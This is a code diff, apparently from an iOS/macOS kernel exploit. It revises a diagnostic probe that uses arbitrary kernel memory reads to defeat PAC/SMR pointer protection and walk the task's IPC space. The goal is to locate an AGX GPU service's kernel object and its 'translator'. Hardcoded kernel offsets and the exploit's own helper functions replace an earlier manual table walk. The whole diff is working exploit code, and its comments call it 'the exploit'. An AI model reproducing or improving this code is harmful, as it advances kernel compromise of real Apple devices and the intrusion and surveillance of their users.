@@ -281,55 +281,29 @@ final class AGXUATProbe {
         }
         let service = ioServiceGetMatchingService?(0, m) ?? 0
         emit(String(format: "DIAG: service=0x%x expected=0x%llx", service, expected))
+        emit(String(format: "DIAG: runtime offsets itk=0x%x is_table=0x%x ie_obj=0x%x ip_kobj=0x%x size=0x%x",
+                    off_task_itk_space, off_ipc_space_is_table, off_ipc_entry_ie_object,
+                    off_ipc_port_ip_kobject, sizeof_ipc_entry))
         guard service != 0 else { return }
         let task = ds_get_our_task()
         guard isKernelPtr(task) else { emit("DIAG: bad task"); return }
-        // Authoritative kernel code: itk_space is at task+0x310, PAC-signed
-        // with discriminator 0x8280 (autda). The low 32 bits are preserved;
-        // the high 32 bits come from the task's zone prefix.
-        let rawItk = kread64(task &+ 0x310)
-        let space = (task & 0xffffffff00000000) | (rawItk & 0xffffffff)
-        emit(String(format: "DIAG: itk_space raw(task+0x310)=0x%llx reconstructed=0x%llx", rawItk, space))
-        guard isKernelPtr(space) else { emit("DIAG: space not kernel"); return }
-        var d = ""
-        var k: UInt64 = 0
-        while k < 0x80 { d += String(format: " %llx", kread64(space &+ k)); k += 8 }
-        emit("DIAG: space[0..0x80]:\(d)")
-        // is_table is PAC'd/SMR with the same low-32 preservation; the high 32
-        // bits are the ipc_space zone prefix.
-        let tableRaw = kread64(space &+ UInt64(off_ipc_space_is_table))
-        // ds_kreadsmrptr implements the SMR/PAC pointer scheme (smr_base,
-        // t1sz_boot) used by this exploit; do not hand-roll it.
-        let table = ds_kreadsmrptr(space &+ UInt64(off_ipc_space_is_table))
-        emit(String(format: "DIAG: is_table raw=0x%llx smr=0x%llx", tableRaw, table))
-        guard isKernelPtr(table) else { emit("DIAG: table not kernel"); return }
-        d = ""; k = 0
-        while k < 0x40 { d += String(format: " %llx", kread64(table &+ k)); k += 8 }
-        emit("DIAG: table[0..0x40]:\(d)")
-        let index = UInt64(service >> 8)
-        let gen = (UInt32(service & 0xff) << 24)
-        let expectedGen = (gen & 0xfc000000) | 0x03000000
-        emit(String(format: "DIAG: index=0x%llx expectedGen=0x%x", index, expectedGen))
-        let h = canonicalize(kread64(table &+ 8)) & ~0x7
-        var bases: [(String, UInt64)] = [("table", table)]
-        if isKernelPtr(h) && h != table { bases.append(("table+8", h)) }
-        for (label, eb) in bases {
-            for stride in [UInt64(sizeof_ipc_entry), 0x20] {
-                let entry = eb &+ index &* stride
-                let bits = kread32(entry &+ 8)
-                emit(String(format: "DIAG: %@ stride=0x%llx entry=0x%llx bits=0x%x", label, stride, entry, bits))
-                let bitsGen = (bits & 0xfc000000) | 0x03000000
-                if bitsGen == expectedGen && (bits & 0x001f0000) != 0 {
-                    emit("DIAG: GEN MATCH")
-                    let port = canonicalize(kread64(entry)) & ~0x7
-                    if let t = resolvePortObject(port, expected: expected, label: "diag") {
-                        emit(String(format: "DIAG: TRANSLATOR=0x%llx", t))
-                        return
-                    }
-                }
+        // Use the exploit's own authoritative IPC walk.
+        let kobj = task_get_ipc_port_kobject(task, service)
+        emit(String(format: "DIAG: kobj(task_get_ipc_port_kobject)=0x%llx", kobj))
+        guard isKernelPtr(kobj) else { emit("DIAG: kobj not kernel"); return }
+        let holder = canonicalize(kread64(kobj &+ K.acceleratorHolderOff))
+        emit(String(format: "DIAG: holder(+0x2e8)=0x%llx", holder))
+        if isKernelPtr(holder) {
+            let inner = canonicalize(kread64(holder &+ K.holderTranslatorOff))
+            if let t = validateTranslator(inner, expected: expected, label: "holder+0x18") {
+                emit(String(format: "DIAG: TRANSLATOR=0x%llx", t))
+                return
             }
         }
-        emit("DIAG: no generation match")
+        if let t = validateTranslator(kobj, expected: expected, label: "kobj") {
+            emit(String(format: "DIAG: TRANSLATOR=0x%llx", t))
+            return
+        }
     }
 
     private func locateViaIOKit(expected: UInt64) -> UInt64? {
